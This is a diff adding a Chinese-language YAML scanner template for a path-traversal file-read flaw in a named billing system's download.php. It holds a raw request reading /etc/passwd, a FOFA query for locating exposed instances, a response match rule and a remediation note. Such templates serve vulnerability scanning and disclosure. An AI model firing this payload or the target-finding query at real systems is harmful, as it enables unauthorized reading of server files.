@@ -1,0 +1,84 @@
+Id:
+VulnIde: 'vuln-Tss-0028-2'
+Name: '蓝海卓越计费管理系统 download.php 任意文件读取漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/download.phpfile=../../../../../etc/passwd'
+    Headers: |-
+      Cookie: PHPSESSID=qkoqsiilc4dol8s4e9d7ta15g7; mylang=zh_s
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: 'root:x:0:0'
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】蓝海卓越计费管理系统 download.php 任意文件读取漏洞
+
+  漏洞描述
+
+  蓝海卓越计费管理系统 download.php文件存在任意文件读取漏洞，攻击者通过 ../ 遍历目录可以读取服务器上的敏感文件
+
+  漏洞影响
+
+  Note
+
+  蓝海卓越计费管理系统
+
+  FOFA
+
+  Note
+
+  title=="蓝海卓越计费管理系统"
+
+  漏洞复现
+
+  登录页面如下
+
+
+
+
+
+  出现漏洞的文件为 download.php ，其中 file参数 存在用户可控
+
+  发送如下请求包
+
+  GET /download.phpfile=../../../../../etc/passwd HTTP/1.1
+  Host: 
+  Cache-Control: max-age=0
+  Upgrade-Insecure-Requests: 1
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/90.0.4430.93 Safari/537.36
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9,en-US;q=0.8,en;q=0.7,zh-TW;q=0.6
+  Cookie: PHPSESSID=qkoqsiilc4dol8s4e9d7ta15g7; mylang=zh_s
+  Connection: close
+
+
+
+
+
+  Goby & POC
+  【判定依据】响应体出现 `root:x:0:0`（Linux /etc/passwd 首行）——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-1278）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
